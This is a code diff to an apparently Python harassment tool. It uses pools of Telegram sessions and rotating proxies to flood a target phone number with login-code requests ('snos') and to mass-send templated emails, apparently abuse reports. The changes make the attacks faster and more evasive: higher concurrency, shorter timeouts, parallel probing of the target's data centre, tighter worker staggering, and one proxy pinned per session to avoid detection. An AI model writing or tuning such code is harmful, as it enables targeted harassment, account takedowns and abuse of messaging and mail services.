@@ -61,7 +61,7 @@ class _FastClient(TelegramClient):
     progress screen counting for an hour. Fail in seconds instead and let the
     pool hand the job to the next session."""
 
-    _FAST = {"timeout": 20, "request_retries": 1, "connection_retries": 1,
+    _FAST = {"timeout": 12, "request_retries": 1, "connection_retries": 1,
              "retry_delay": 1}
 
     def __init__(self, *args, **kwargs):
@@ -1363,7 +1363,7 @@ def _px_alive(px) -> bool:
         return True
 
 
-async def _connect_safe(client, timeout: float = 12) -> None:
+async def _connect_safe(client, timeout: float = 8) -> None:
     """Telethon sessions can be briefly locked by another process/runner.
     Two capped attempts, then the pinned proxy is benched so the next session
     does not inherit the same dead IP."""
@@ -2183,14 +2183,14 @@ async def mail_send_one(sender: str, pwd: str, host: str,
         await aiosmtplib.send(
             msg, sender=sender, recipients=[receiver],
             hostname=host, port=port, use_tls=True,
-            username=sender, password=pwd, timeout=25)
+            username=sender, password=pwd, timeout=12)
         return True, "sent"
     except Exception as e1:
         try:
             await aiosmtplib.send(
                 msg, sender=sender, recipients=[receiver],
                 hostname=host, port=587, start_tls=True,
-                username=sender, password=pwd, timeout=25)
+                username=sender, password=pwd, timeout=12)
             return True, "sent(587)"
         except Exception as e2:
             return False, f"{type(e1).__name__}/{type(e2).__name__}"
@@ -2241,7 +2241,7 @@ async def mail_bulk_send(target: str, reason_key: str) -> dict:
     random.shuffle(plan)
 
     rows = []
-    sem = asyncio.Semaphore(8)
+    sem = asyncio.Semaphore(24)
     used_bodies: set = set()
     theme_label = REASONS.get(reason_key, REASONS["other"])["l"]
 
@@ -2354,10 +2354,11 @@ _HTTP_UA = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
 
 def _http_proxy_session(px_url: str | None):
     """ClientSession riding one proxy; socks via ProxyConnector, direct if None."""
+    tmo = aiohttp.ClientTimeout(total=6, connect=4)
     if not px_url:
-        return aiohttp.ClientSession()
+        return aiohttp.ClientSession(timeout=tmo)
     return aiohttp.ClientSession(
-        connector=ProxyConnector.from_url(px_url, rdns=True))
+        connector=ProxyConnector.from_url(px_url, rdns=True), timeout=tmo)
 
 
 _EXIT_IP_CACHE: dict[str, tuple[float, str]] = {}
@@ -2378,20 +2379,29 @@ async def proxy_exit_ip(px: tuple | None) -> str:
     if hit and now - hit[0] < 600:
         return hit[1]
     try:
-        async with _http_proxy_session(url) as sess:
-            for echo in ("https://api.ipify.org", "https://ipinfo.io/ip"):
-                try:
-                    async with sess.get(
-                            echo, timeout=aiohttp.ClientTimeout(total=6)) as r:
-                        ip = (await r.text()).strip()
-                        if re.fullmatch(r"[0-9a-fA-F:.]+", ip):
-                            _EXIT_IP_CACHE[url] = (now, ip)
-                            return ip
-                except Exception:
-                    continue
+        # python-socks' own handshake ignores aiohttp's ClientTimeout: a dead
+        # node ran this call for 61s before the socket gave up. Wall clock.
+        ip = await asyncio.wait_for(_exit_ip_probe(url), timeout=7)
+        if ip:
+            _EXIT_IP_CACHE[url] = (now, ip)
+            return ip
     except Exception:
         pass
     return host
+
+
+async def _exit_ip_probe(url: str) -> str:
+    async with _http_proxy_session(url) as sess:
+        for echo in ("https://api.ipify.org", "https://ipinfo.io/ip"):
+            try:
+                async with sess.get(
+                        echo, timeout=aiohttp.ClientTimeout(total=4)) as r:
+                    ip = (await r.text()).strip()
+                    if re.fullmatch(r"[0-9a-fA-F:.]+", ip):
+                        return ip
+            except Exception:
+                continue
+    return ""
 
 
 def _snos_rand_email() -> str:
@@ -2478,7 +2488,9 @@ def _phone_dc_key(phone: str) -> str:
 async def snos_probe_dc(phone: str, sessions: list[Path],
                         proxies: list) -> int:
     """Which DC owns the phone. A wrong-DC probe costs one connect: the
-    PHONE_MIGRATE_N error carries the answer before any code is sent."""
+    PHONE_MIGRATE_N error carries the answer before any code is sent.
+    Six sessions probe at once and the first answer cancels the rest - a
+    dead pin used to queue minutes behind a live one."""
     from telethon.errors import PhoneMigrateError
     from telethon.tl.functions.auth import SendCodeRequest
     from telethon.tl.types import CodeSettings
@@ -2488,13 +2500,13 @@ async def snos_probe_dc(phone: str, sessions: list[Path],
         return 0
     if key in _PHONE_DC:
         return _PHONE_DC[key]
-    for sess in list(sessions)[:5]:
+
+    async def _one(sess: Path) -> int:
         name = sess.stem
+        fp = session_fingerprint(name)
         client = None
-        dc = 0
         try:
             async with _session_lock(sess):
-                fp = session_fingerprint(name)
                 client = TelegramClient(
                     str(sess.with_suffix("")), fp["api_id"], fp["api_hash"],
                     proxy=pin_for_session(name, proxies),
@@ -2502,27 +2514,43 @@ async def snos_probe_dc(phone: str, sessions: list[Path],
                     system_version=fp["system_version"],
                     app_version=fp["app_version"],
                     lang_code=fp["lang_code"], flood_sleep_threshold=0)
+                await _connect_safe(client)
+                if not await client.is_user_authorized():
+                    return 0
                 try:
-                    await _connect_safe(client)
-                    if not await client.is_user_authorized():
-                        continue
-                    try:
-                        await asyncio.wait_for(client(SendCodeRequest(
-                            phone_number=phone, api_id=fp["api_id"],
-                            api_hash=fp["api_hash"], settings=CodeSettings())),
-                            timeout=45)
-                        dc = session_dc_id(sess)
-                    except PhoneMigrateError as e:
-                        dc = int(e.new_dc)
-                finally:
-                    await client.disconnect()
-            if dc:
-                _PHONE_DC[key] = dc
-                log.info("snos dc: phone ...%s -> DC%d", key[-4:], dc)
-                return dc
+                    await asyncio.wait_for(client(SendCodeRequest(
+                        phone_number=phone, api_id=fp["api_id"],
+                        api_hash=fp["api_hash"], settings=CodeSettings())),
+                        timeout=30)
+                    return session_dc_id(sess)
+                except PhoneMigrateError as e:
+                    return int(e.new_dc)
         except Exception:
-            continue
-    return 0
+            return 0
+        finally:
+            if client is not None:
+                try:
+                    await client.disconnect()
+                except Exception:
+                    pass
+
+    tasks = {asyncio.create_task(_one(s)) for s in list(sessions)[:6]}
+    try:
+        while tasks:
+            done, tasks = await asyncio.wait(
+                tasks, return_when=asyncio.FIRST_COMPLETED)
+            for t in done:
+                dc = 0
+                if not t.cancelled() and t.exception() is None:
+                    dc = t.result() or 0
+                if dc:
+                    _PHONE_DC[key] = dc
+                    log.info("snos dc: phone ...%s -> DC%d", key[-4:], dc)
+                    return dc
+        return 0
+    finally:
+        for t in tasks:
+            t.cancel()
 
 
 def snos_dc_split(phone: str, sessions: list[Path]) -> tuple[list[Path], int, int]:
@@ -5062,11 +5090,8 @@ async def _snos_wave_worker(session_path: Path, phone: str, proxies: list[tuple]
     rows = []
     await asyncio.sleep(offset)
     name = session_path.stem
-    alive, why = await _session_alive(session_path, pin_for_session(name, proxies))
-    if not alive:
-        rows.append({"name": name, "proxy": "direct", "status": f"сессия мертва ({why})",
-                     "ok": False, "attempt": 0})
-        return rows
+    # no upfront alive probe: snos_sendcode_one already reports "not authorized"
+    # in one connect, the probe was a second full connect per session
     for attempt in range(attempts):
         # sticky single-IP pin — one session never shoots from two IPs
         px = pin_for_session(name, proxies)
@@ -5083,6 +5108,11 @@ async def _snos_wave_worker(session_path: Path, phone: str, proxies: list[tuple]
             progress["sc_done"] = progress.get("sc_done", 0) + 1
             if r.get("ok"):
                 progress["sc_ok"] = progress.get("sc_ok", 0) + 1
+        if not r.get("ok") and "не авторизована" in str(r.get("status", "")):
+            if progress is not None:
+                progress["sc_total"] = max(
+                    progress.get("sc_total", 0) - (attempts - attempt - 1), 0)
+            break
         if r.get("migrate"):
             # wrong DC: no further attempt from this session can land
             if progress is not None:
@@ -5136,7 +5166,7 @@ async def snos_flood_sendcode(phone: str, progress: dict | None = None) -> list[
     if progress is not None:
         progress["sc_total"] = len(pool) * SNOS_ATTEMPTS_PER_SESSION
     workers = [_snos_wave_worker(s, phone, proxies, SNOS_ATTEMPTS_PER_SESSION,
-                                 i * 1.2, i, progress)
+                                 i * 0.35, i, progress)
                for i, s in enumerate(pool)]
     waves = await asyncio.gather(*workers)
     out = [r for rows in waves for r in rows]
